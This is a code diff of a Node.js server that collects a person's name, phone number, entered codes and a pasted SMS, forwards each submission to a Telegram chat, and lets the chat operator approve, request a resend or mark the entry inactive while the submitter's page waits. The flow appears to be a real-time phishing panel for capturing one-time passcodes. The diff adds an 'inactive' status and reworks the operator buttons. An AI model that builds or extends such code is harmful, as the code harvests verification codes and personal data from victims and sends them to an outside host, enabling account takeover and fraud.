@@ -34,17 +34,16 @@ function writeData(data) {
 const TELEGRAM_BOT_TOKEN = process.env.TELEGRAM_BOT_TOKEN || 'YOUR_BOT_TOKEN_HERE';
 const TELEGRAM_CHAT_ID = process.env.TELEGRAM_CHAT_ID || 'YOUR_CHAT_ID_HERE';
 
-// Helper to generate the Telegram Message
 function generateMessageText(appData, status) {
     let statusText = '';
     if (status === 'approved') statusText = '✅ *STATUS: APPROVED*';
     else if (status === 'rejected') statusText = '❌ *STATUS: REJECTED*';
     else if (status === 'resend') statusText = '🔄 *STATUS: RESEND REQUESTED*';
+    else if (status === 'inactive') statusText = '⛔ *STATUS: INACTIVE*';
     else statusText = '⏳ *STATUS: PENDING*';
 
     let smsSection = '';
     if (appData.sms) {
-        // Wrapping the SMS in backticks (`) makes it tap-to-copy in Telegram
         smsSection = `\n💬 *Pasted SMS:* \n\`${appData.sms}\`\n`;
     }
 
@@ -64,10 +63,9 @@ ${statusText}
 `;
 }
 
-// 1. Endpoint for Initial Submission
+// 1. Initial Submission
 app.post('/api/submit-initial', async (req, res) => {
     const { firstName, lastName, phone, code } = req.body;
-
     const appData = { firstName, lastName, phone, code, sms: null, finalCode: null };
     writeData({ status: 'pending', application: appData });
 
@@ -96,13 +94,12 @@ app.post('/api/submit-initial', async (req, res) => {
     }
 });
 
-// 2. Endpoint for SMS Submission
+// 2. SMS Submission
 app.post('/api/submit-sms', async (req, res) => {
     const { sms } = req.body;
-    
     const data = readData();
     data.application.sms = sms;
-    data.status = 'pending'; // Reset to pending
+    data.status = 'pending';
     writeData(data);
 
     const messageText = generateMessageText(data.application, 'pending');
@@ -131,19 +128,21 @@ app.post('/api/submit-sms', async (req, res) => {
     }
 });
 
-// 3. Endpoint for Final Code Submission
+// 3. Final Submission
 app.post('/api/submit-final', async (req, res) => {
     const { finalCode } = req.body;
-    
     const data = readData();
     data.application.finalCode = finalCode;
     data.status = 'pending';
     writeData(data);
 
     const messageText = generateMessageText(data.application, 'pending');
+    
+    // Updated buttons for final approval
     const replyMarkup = {
         inline_keyboard: [
-            [{ text: "✅ FINAL APPROVE", callback_data: "approve" }, { text: "❌ FINAL REJECT", callback_data: "reject" }]
+            [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "🔄 RESEND", callback_data: "resend" }],
+            [{ text: "⛔ INACTIVE", callback_data: "inactive" }]
         ]
     };
 
@@ -165,13 +164,12 @@ app.post('/api/submit-final', async (req, res) => {
     }
 });
 
-// Endpoint for frontend polling
+// Endpoints for polling and resetting
 app.get('/api/status', (req, res) => {
     const data = readData();
     res.json({ status: data.status });
 });
 
-// Endpoint to reset status back to pending (used after resend)
 app.post('/api/reset-status', (req, res) => {
     const data = readData();
     data.status = 'pending';
@@ -179,7 +177,7 @@ app.post('/api/reset-status', (req, res) => {
     res.json({ success: true });
 });
 
-// Webhook for Telegram button clicks
+// Webhook for Telegram
 app.post('/api/telegram-webhook', (req, res) => {
     const { callback_query } = req.body;
     
@@ -190,24 +188,22 @@ app.post('/api/telegram-webhook', (req, res) => {
         
         const data = readData();
         
-        // Handle different actions
-        if (action === 'approve') {
-            data.status = 'approved';
-        } else if (action === 'reject') {
-            data.status = 'rejected';
-        } else if (action === 'resend') {
-            data.status = 'resend';
-        }
+        if (action === 'approve') data.status = 'approved';
+        else if (action === 'reject') data.status = 'rejected';
+        else if (action === 'resend') data.status = 'resend';
+        else if (action === 'inactive') data.status = 'inactive';
         
         writeData(data);
 
         const updatedText = generateMessageText(data.application, data.status);
 
-        // Update the telegram message (remove buttons if it's a final action)
+        // Clear buttons if final action (approve/inactive), keep them if resend
         let inlineKeyboard = [];
         if (action === 'resend') {
-            // Keep buttons for resend so you can try again after they paste a new SMS
-            inlineKeyboard = [[{ text: "✅ APPROVE", callback_data: "approve" }, { text: "❌ REJECT", callback_data: "reject" }]];
+             inlineKeyboard = [
+                [{ text: "✅ APPROVE", callback_data: "approve" }, { text: "🔄 RESEND", callback_data: "resend" }],
+                [{ text: "⛔ INACTIVE", callback_data: "inactive" }]
+            ];
         }
 
         fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/editMessageText`, {
